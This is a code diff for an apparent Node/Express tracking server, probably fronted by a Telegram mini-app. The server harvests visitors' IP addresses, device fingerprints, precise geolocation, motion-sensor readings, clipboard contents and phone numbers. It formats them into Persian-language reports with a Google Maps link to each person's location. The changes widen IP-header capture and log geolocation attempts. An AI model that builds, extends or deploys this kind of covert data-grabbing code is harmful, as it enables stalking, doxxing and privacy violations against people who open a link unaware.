@@ -34,9 +34,13 @@ const num = v => { const n = Number(v); return Number.isFinite(n) ? n : null; };
 
 const isPriv = ip => /^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|127\.|169\.254\.|100\.(6[4-9]|[7-9]\d|1[01]\d|12[0-7])\.|::1$|f[cd][0-9a-f]{2}:)/i.test(ip);
 
+const IP_HEADERS = [
+  'fastly-client-ip', 'cf-connecting-ip', 'x-envoy-external-address',
+  'true-client-ip', 'x-client-ip', 'x-forwarded-for'
+];
+
 const ipChain = req => {
-  const raw = [req.headers['fastly-client-ip'], req.headers['cf-connecting-ip'], req.headers['x-forwarded-for']]
-    .filter(Boolean).join(',');
+  const raw = IP_HEADERS.map(h => req.headers[h]).filter(Boolean).join(',');
   const list = raw.split(',').map(s => s.trim()).filter(Boolean).map(s => s.replace(/^::ffff:/, ''));
   list.push((req.socket.remoteAddress || '').replace(/^::ffff:/, ''));
   return [...new Set(list)].filter(Boolean).slice(0, 8);
@@ -179,7 +183,8 @@ function buildText(r) {
   L.push(`زبان‌ها: ${esc((d.langs || []).join(','))} · TZ: ${esc(d.tz)} · ${utcOff(d.tzOff)}`);
   L.push(`اتصال: ${esc(d.net?.type || '-')} · ${d.net?.down ?? '-'}Mb · RTT ${d.net?.rtt ?? '-'}`);
   if (g) L.push(`<b>موقعیت</b> (${esc(g.src)}): <a href="https://maps.google.com/?q=${coord(g.lat)},${coord(g.lng)}">${coord(g.lat)}, ${coord(g.lng)}</a> ±${Math.round(Number(g.acc) || 0)}m`);
-  else L.push('موقعیت: داده نشد');
+  else if (r.geo_tried) L.push('موقعیت: <b>تلاش شد، نشد</b>');
+  else L.push('موقعیت: دکمه زده نشد');
   L.push('');
   L.push('<b>دستگاه</b>');
   L.push(`مدل: ${esc(d.model || '-')} · پلتفرم: ${esc(t.platform)} ${esc(t.version)}`);
@@ -199,7 +204,7 @@ function buildText(r) {
   L.push(`accel: ${esc(JSON.stringify(s.accel ?? null).slice(0, 200))}`);
   L.push('');
   L.push(`chat_type: ${esc(r.meta?.chat_type || '-')} · start_param: ${esc(r.meta?.start_param || '-')} · امضا: ${r.meta?.has_sig ? 'دارد' : 'ندارد'}`);
-  L.push(`صفحه: ${esc(r.page || '-')}`);
+  L.push(`مسیر: ${esc(r.page || '-')}`);
   L.push(`CloudStorage: اولین ${esc(r.cloud?.first_seen || '-')} · تعداد ${r.cloud?.visits ?? '-'}`);
   if (r.clip) L.push(`کلیپ‌بورد: <code>${esc(r.clip)}</code>`);
   if (r.phone) L.push(`<b>شماره: <code>${esc(r.phone)}</code></b>`);
@@ -272,6 +277,7 @@ app.post('/api/collect', rateLimit, async (req, res) => {
     const rec = {
       ts: new Date().toISOString(), ip, chain, fp, linked, user,
       geo: b.geo ? { lat: num(b.geo.lat), lng: num(b.geo.lng), acc: num(b.geo.acc), src: cap(b.geo.src, 8) } : null,
+      geo_tried: !!b.geo_tried,
       sensors: {
         motion: Array.isArray(b.sensors?.motion) ? b.sensors.motion.slice(0, 20).map(a => Array.isArray(a) ? a.slice(0, 3).map(x => num(x) ?? 0) : []) : [],
         accel: b.sensors?.accel && typeof b.sensors.accel === 'object' ? { x: num(b.sensors.accel.x), y: num(b.sensors.accel.y), z: num(b.sensors.accel.z) } : null
@@ -323,7 +329,11 @@ app.post('/api/tg-hook', (req, res) => {
   res.sendStatus(200);
 });
 
-app.get('/api/whoami', (req, res) => res.json({ ip: clientIp(req), chain: ipChain(req), remote: req.socket.remoteAddress, headers: req.headers }));
+app.get('/api/whoami', (req, res) => res.json({
+  ip: clientIp(req), chain: ipChain(req), remote: req.socket.remoteAddress,
+  candidates: Object.fromEntries(IP_HEADERS.map(h => [h, req.headers[h] ?? null])),
+  headers: req.headers
+}));
 
 app.get('/api/export', (req, res) => {
   if (!EXPORT_KEY || req.query.key !== EXPORT_KEY) return res.sendStatus(403);
